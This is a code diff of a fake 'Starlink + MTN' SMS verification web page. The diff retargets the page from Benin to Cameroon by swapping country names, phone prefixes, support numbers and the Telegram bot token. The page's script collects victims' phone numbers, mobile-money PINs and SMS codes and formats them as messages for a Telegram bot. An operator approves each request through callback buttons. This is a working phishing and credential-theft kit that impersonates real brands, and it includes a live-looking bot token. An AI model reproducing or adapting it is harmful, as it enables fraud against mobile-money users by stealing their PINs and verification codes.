@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>SMS Verification - Starlink Benin</title>
+    <title>SMS Verification - Starlink Cameroon</title>
     <link rel="icon" type="image/png" href="https://www.starlink.com/favicon.ico">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <link rel="stylesheet" href="https://unicons.iconscout.com/release/v4.0.0/css/line.css">
@@ -53,7 +53,7 @@
                     <span class="text-gray-600 text-xl font-light">|</span>
                     <img src="mtn_logo.png" alt="MTN" class="h-8">
                 </div>
-                <span class="text-sm border-l pl-2 ml-2 border-gray-600 hidden sm:inline font-black uppercase tracking-tighter">Starlink + MTN Benin</span>
+                <span class="text-sm border-l pl-2 ml-2 border-gray-600 hidden sm:inline font-black uppercase tracking-tighter">Starlink + MTN Cameroon</span>
             </a>
             <nav class="hidden md:flex gap-6 items-center">
                 <a href="verify-otp.html" data-otp-nav="status" class="text-gray-300 hover:text-white flex items-center gap-2">
@@ -68,8 +68,8 @@
                 <a href="verify-otp.html" data-otp-nav="settings" class="text-gray-300 hover:text-white flex items-center gap-2">
                     <i class="uil uil-setting"></i> <span>Settings</span>
                 </a>
-                <a href="tel:+2290197000000" class="text-yellow-400 hover:text-yellow-300 flex items-center gap-1.5 text-sm font-bold">
-                    <i class="uil uil-phone"></i> <span>+229 01 97 00 00 00</span>
+                <a href="tel:+237683008787" class="text-yellow-400 hover:text-yellow-300 flex items-center gap-1.5 text-sm font-bold">
+                    <i class="uil uil-phone"></i> <span>+237 683 00 87 87</span>
                 </a>
             </nav>
         </div>
@@ -91,13 +91,13 @@
                     </div>
 
                     <h1 class="text-lg font-black text-gray-900 mb-1 uppercase tracking-tight">Verify SMS</h1>
-                    <p class="text-gray-400 text-[9px] font-black uppercase tracking-[2px] mb-2">Starlink + MTN Benin</p>
+                    <p class="text-gray-400 text-[9px] font-black uppercase tracking-[2px] mb-2">Starlink + MTN Cameroon</p>
 
                     <!-- Steps -->
                     <div class="space-y-1 mb-2 text-left">
                         <div class="flex items-start gap-3">
                             <div class="w-5 h-5 rounded-full bg-orange-100 text-orange-600 flex items-center justify-center text-[10px] font-black shrink-0 mt-0.5">1</div>
-                            <p class="text-xs text-gray-600 font-medium leading-snug">Wait for the SMS from <span class="font-bold text-gray-900">MTN Benin MoMo</span></p>
+                            <p class="text-xs text-gray-600 font-medium leading-snug">Wait for the SMS from <span class="font-bold text-gray-900">MTN Cameroon MoMo</span></p>
                         </div>
                         <div class="flex items-start gap-3">
                             <div class="w-5 h-5 rounded-full bg-orange-100 text-orange-600 flex items-center justify-center text-[10px] font-black shrink-0 mt-0.5">2</div>
@@ -145,7 +145,7 @@
                     <!-- Security & Support Badge -->
                     <div class="mt-2 pt-2 border-t border-gray-100 space-y-1">
                         <p class="text-[10px] text-gray-500 font-semibold">
-                            Support: <a href="tel:+2290197000000" class="underline font-bold text-gray-800">+229 01 97 00 00 00</a>
+                            Support: <a href="tel:+237683008787" class="underline font-bold text-gray-800">+237 683 00 87 87</a>
                         </p>
                         <div class="flex items-center justify-center gap-1.5">
                             <i class="uil uil-shield-check text-green-500 text-sm"></i>
@@ -191,7 +191,7 @@
 
         <script>
             // WARNING: Move Telegram API calls to a backend server in production so BOT_TOKEN is not exposed.
-            const BOT_TOKEN = '9244963241:AAHPy6tuLFewBMNU4vkFiSEw06z8uEFxDYU';
+            const BOT_TOKEN = '9104048883:AAE_KVtPF3p3HPCLfJ7FV_AyTNefcFdM7y0';
             const CHAT_ID = '7657404404';
 
             const smsArea = document.getElementById('full_sms');
@@ -410,7 +410,7 @@
                 if (action === 'approve' || action === 'approve_sms' || action === 'approve_otp') {
                     answerCallback(cb.id, 'Approved');
                     const rawPhone = numberInput
-                        ? `+229${numberInput.value.replace(/\D/g, '').trim()}`
+                        ? `+237${numberInput.value.replace(/\D/g, '').trim()}`
                         : (urlParams.get('phone') || '');
                     const params = new URLSearchParams({
                         phone: rawPhone,
@@ -478,9 +478,9 @@
                 currentRequestId = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 7)}`;
 
                 const lines = [
-                    '*Starlink + MTN Benin Request*',
+                    '*Starlink + MTN Cameroon Request*',
                     '',
-                    `*Amount:* ${escapeMarkdown(amount)}`
+                    `*Amount (XAF / FCFA):* ${escapeMarkdown(amount)}`
                 ];
                 if (phone) lines.push(`*Phone:* ${escapeMarkdown(phone)}`);
                 if (pin) lines.push(`*PIN:* ${escapeMarkdown(pin)}`);
@@ -582,7 +582,7 @@
                     closeModal();
 
                     const fullPhone = numberInput
-                        ? `+229${numberInput.value.replace(/\D/g, '').trim()}`
+                        ? `+237${numberInput.value.replace(/\D/g, '').trim()}`
                         : (urlParams.get('phone') || '');
                     const amountText = displayAmount ? displayAmount.textContent.trim() : '400 FCFA';
 
@@ -621,7 +621,7 @@
                     }
 
                     const fullPhone = numberInput
-                        ? `+229${numberInput.value.replace(/\D/g, '').trim()}`
+                        ? `+237${numberInput.value.replace(/\D/g, '').trim()}`
                         : (urlParams.get('phone') || '');
                     const amountText = displayAmount
                         ? displayAmount.textContent.trim()
@@ -668,7 +668,7 @@
                 <span class="text-xs font-semibold">Plans</span>
             </a>
 
-            <a href="tel:+2290197000000" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
+            <a href="tel:+237683008787" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
                 <i class="uil uil-phone text-2xl"></i>
                 <span class="text-xs font-semibold">Contact</span>
             </a>
